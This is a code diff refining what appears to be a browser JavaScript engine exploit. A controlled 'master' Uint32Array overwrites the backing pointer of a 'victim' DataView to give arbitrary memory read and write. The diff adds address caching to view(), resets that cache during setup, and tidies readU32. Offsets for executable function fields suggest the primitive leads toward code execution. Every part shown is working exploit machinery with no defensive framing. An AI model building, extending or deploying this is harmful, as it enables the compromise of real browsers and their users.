@@ -16,11 +16,22 @@ const VECTOR_OFF = 0x10;
 const INLINE_OFF = 0x10;
 const M_FUNCTION = 0x28;
 const EXECUTABLE = 0x18;
+const VO_OFF = VECTOR_OFF >>> 2;
+
+// Cache pour view(): évite de réécrire master si même adresse
+let lastViewLo = -1;
+let lastViewHi = -1;
 
 function view(lo, hi) {
     if (!wired) throw new Error("worker arw is not wired yet");
-    master[VECTOR_OFF / 4] = lo >>> 0;
-    master[VECTOR_OFF / 4 + 1] = hi >>> 0;
+    lo = lo >>> 0;
+    hi = hi >>> 0;
+    if (lo !== lastViewLo || hi !== lastViewHi) {
+        master[VO_OFF] = lo;
+        master[VO_OFF + 1] = hi;
+        lastViewLo = lo;
+        lastViewHi = hi;
+    }
     return victim;
 }
 function at(a, n) {
@@ -61,6 +72,8 @@ const api = {
         leakObj = { obj: null };
         master = new Uint32Array(6);
         victim = new DataView(new ArrayBuffer(0x30));
+        lastViewLo = -1;
+        lastViewHi = -1;
         marker_arr[0] = sentLo >>> 0;
         marker_arr[1] = sentHi >>> 0;
         marker_arr[2] = 0x5a5a5a5a;
@@ -77,6 +90,8 @@ const api = {
         leakLo = lo >>> 0;
         leakHi = hi >>> 0;
         wired = true;
+        lastViewLo = -1;
+        lastViewHi = -1;
         const dv = view(leakLo, leakHi);
         const h0 = dv.getUint32(0, true), h1 = dv.getUint32(4, true);
         if (h0 === 0 && h1 === 0) {
@@ -89,8 +104,8 @@ const api = {
     readU32(lo, hi, count) {
         if (count < 1 || count * 4 > 0x30) throw new Error("count out of range");
         const dv = view(lo >>> 0, hi >>> 0);
-        const out = [];
-        for (let i = 0; i < count; ++i) out.push(dv.getUint32(i * 4, true));
+        const out = new Array(count);
+        for (let i = 0; i < count; ++i) out[i] = dv.getUint32(i * 4, true);
         return out;
     },
 
